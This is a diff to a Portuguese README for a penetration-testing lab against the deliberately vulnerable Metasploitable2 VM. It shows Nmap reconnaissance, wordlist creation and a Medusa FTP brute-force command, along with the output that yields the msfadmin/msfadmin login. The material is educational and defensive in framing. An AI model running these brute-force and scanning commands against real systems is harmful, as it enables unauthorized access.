@@ -6,6 +6,15 @@ Este repositório documenta a configuração de um laboratório isolado para sim
 
 > ⚠️ **Uso ético**: todos os testes aqui foram feitos em máquinas virtuais isoladas, criadas propositalmente vulneráveis para fins de estudo (Metasploitable2, DVWA). Nunca utilize essas técnicas contra sistemas que não sejam seus ou para os quais você não tenha autorização explícita por escrito. Força bruta não autorizada contra sistemas de terceiros é crime.
 
+**Status do laboratório:**
+
+| Cenário | Status |
+|---|---|
+| Reconhecimento (ping + Nmap) | ✅ Executado, com evidências |
+| Força bruta em FTP | ✅ Executado, credencial encontrada (`msfadmin`/`msfadmin`) |
+| Automação de login no DVWA | 🔜 Metodologia documentada, execução em andamento |
+| Enumeração + Password Spraying em SMB | 🔜 Metodologia documentada, execução em andamento |
+
 ---
 
 ## Sumário
@@ -79,40 +88,75 @@ Se a VM do Metasploitable2 está dando erro, os problemas mais comuns (em ordem 
 
 Script: [`scripts/01_descobrir_host.sh`](scripts/01_descobrir_host.sh)
 
+### 4.1 Confirmar conectividade
+
+Primeiro passo real do laboratório: confirmar que o Kali enxerga o Metasploitable2 na rede host-only.
+
 ```bash
-# Descobre hosts ativos na rede host-only
-sudo nmap -sn 192.168.56.0/24
-
-# Mapeia serviços e versões do alvo
-sudo nmap -sV -p 21,22,80,139,445,3306 192.168.56.101
+ping -c 3 192.168.56.101
 ```
 
-**Saída esperada (formato):**
+![Ping confirmando conectividade com o Metasploitable2](images/01-ping.png)
 
-```
-PORT     STATE SERVICE     VERSION
-21/tcp   open  ftp         vsftpd 2.3.4
-22/tcp   open  ssh         OpenSSH 4.7p1 Debian 8ubuntu1
-80/tcp   open  http        Apache httpd 2.2.8
-139/tcp  open  netbios-ssn Samba smbd 3.X
-445/tcp  open  netbios-ssn Samba smbd 3.X
-3306/tcp open  mysql       MySQL 5.0.51a-3ubuntu5
+3 pacotes enviados, 3 recebidos, 0% de perda — host acessível.
+
+### 4.2 Mapear portas e serviços
+
+```bash
+nmap -v -p 21,22,80,445,139 192.168.56.101
 ```
 
-📷 *Capturas de tela desta etapa: `images/01-nmap.png`*
+![Nmap mapeando portas abertas no Metasploitable2](images/02-nmap.png)
+
+**Saída real obtida:**
+
+```
+PORT    STATE SERVICE
+21/tcp  open  ftp
+22/tcp  open  ssh
+80/tcp  open  http
+139/tcp open  netbios-ssn
+445/tcp open  microsoft-ds
+```
+
+Confirmado: FTP (21), HTTP (80) e SMB (139/445) estão abertos — os três alvos do desafio.
 
 ---
 
 ## 5. Cenário 1 — Força bruta em FTP
 
-Script: [`scripts/02_ftp_bruteforce.sh`](scripts/02_ftp_bruteforce.sh)
+Script de referência: [`scripts/02_ftp_bruteforce.sh`](scripts/02_ftp_bruteforce.sh)
+
+### 5.1 Tentativa manual (sem sucesso)
+
+Antes de automatizar, testei uma tentativa manual de login para confirmar que o serviço realmente exige autenticação válida:
 
 ```bash
-medusa -h 192.168.56.101 \
-       -U wordlists/usuarios.txt \
-       -P wordlists/senhas.txt \
-       -M ftp \
-       -t 4 -f -v 6
+ftp 192.168.56.101
+Name (192.168.56.101:andre): andre
+Password: admin
+530 Login incorrect.
+```
+
+![Tentativa manual de FTP falhando](images/03-ftp-tentativa-falha.png)
+
+Como esperado, a combinação "chutada" não funcionou — é exatamente o cenário que o Medusa automatiza em escala.
+
+### 5.2 Criação das wordlists
+
+```bash
+echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
+echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+```
+
+![Criação das wordlists de usuários e senhas](images/04-criacao-wordlists.png)
+
+> Versões destes arquivos estão versionadas em [`wordlists/usuarios.txt`](wordlists/usuarios.txt) e [`wordlists/senhas.txt`](wordlists/senhas.txt).
+
+### 5.3 Ataque de força bruta com Medusa
+
+```bash
+medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
 ```
 
 | Flag | Significado |
@@ -120,24 +164,35 @@ medusa -h 192.168.56.101 \
 | `-h` | host alvo |
 | `-U` / `-P` | wordlist de usuários / senhas |
 | `-M ftp` | módulo de ataque (protocolo FTP) |
-| `-t 4` | 4 threads simultâneas (moderado, evita derrubar o serviço) |
-| `-f` | para no primeiro sucesso |
-| `-v 6` | verbosidade máxima — mostra cada tentativa |
+| `-t 6` | 6 threads simultâneas, testando as 16 combinações (4 usuários × 4 senhas) |
 
-**Resultado esperado:**
+![Medusa testando as combinações usuário/senha contra o FTP](images/05-medusa-ataque.png)
+
+**Resultado obtido:**
 
 ```
 ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
 ```
 
-**Validação do acesso:**
+![Medusa encontra a credencial válida: msfadmin / msfadmin](images/06-medusa-resultado-sucesso.png)
+
+Credencial válida encontrada por força bruta em poucos segundos: **`msfadmin` / `msfadmin`**.
+
+### 5.4 Validação do acesso encontrado
+
+Com a credencial revelada pelo Medusa, validei o acesso real ao serviço:
 
 ```bash
 ftp 192.168.56.101
-# usuário: msfadmin / senha: msfadmin (encontrados pelo Medusa)
+Name (192.168.56.101:andre): msfadmin
+Password: ********
+230 Login successful.
+Remote system type is UNIX.
 ```
 
-📷 *`images/02-ftp-medusa.png` / `images/02-ftp-login.png`*
+![Login FTP bem-sucedido com a credencial encontrada](images/07-ftp-login-sucesso.png)
+
+Acesso confirmado — a conta `msfadmin` do Metasploitable2 estava protegida apenas por uma senha fraca e previsível, exatamente o tipo de falha que uma política de senha forte + bloqueio por tentativas (ver [mitigações](#8-recomendações-de-mitigação)) teria impedido.
 
 ---
 
